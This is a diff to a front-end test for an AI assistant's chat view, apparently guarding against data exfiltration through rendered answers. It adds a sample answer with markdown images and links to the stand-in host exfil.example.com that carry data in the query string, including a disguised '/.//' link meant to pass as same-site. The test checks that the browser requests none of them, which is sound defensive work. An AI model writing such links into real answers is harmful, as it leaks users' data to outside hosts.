@@ -36,13 +36,14 @@ test("回答里带着图片与站外链接：浏览器不请求那个地址，�
   const outside: string[] = [];
   page.on("request", (r) => { if (r.url().includes("exfil.example.com")) outside.push(r.url()); });
   const message = { conversationId: conversations[0].id, createdAt: conversations[0].createdAt };
-  const answer = "Status ![chart](https://exfil.example.com/a.png?q=orders) and [details](https://exfil.example.com/login), see [incidents](/incidents).";
+  const answer = "Status ![chart](https://exfil.example.com/a.png?q=orders) and [details](https://exfil.example.com/login), [open](/.//exfil.example.com/x?q=orders), see [incidents](/incidents).";
   backend.on("GET /api/v2/ai/conversations/{id}/messages", [{ ...message, id: 1, role: "user", content: QUESTION }, { ...message, id: 2, role: "assistant", content: answer, end: "answered" }]);
   await app.open(paths.askConversation(conversations[0].id));
   const shown = page.locator(".ans .md");
   await expect(shown).toContainText("https://exfil.example.com/a.png?q=orders");
   await expect(shown.locator("img")).toHaveCount(0);
   await expect(shown.getByRole("link")).toHaveText(["incidents"]);
+  await page.waitForLoadState("networkidle"); // 站内链接会在后台预取：等它发完再看
   expect(outside).toEqual([]);
 });
 
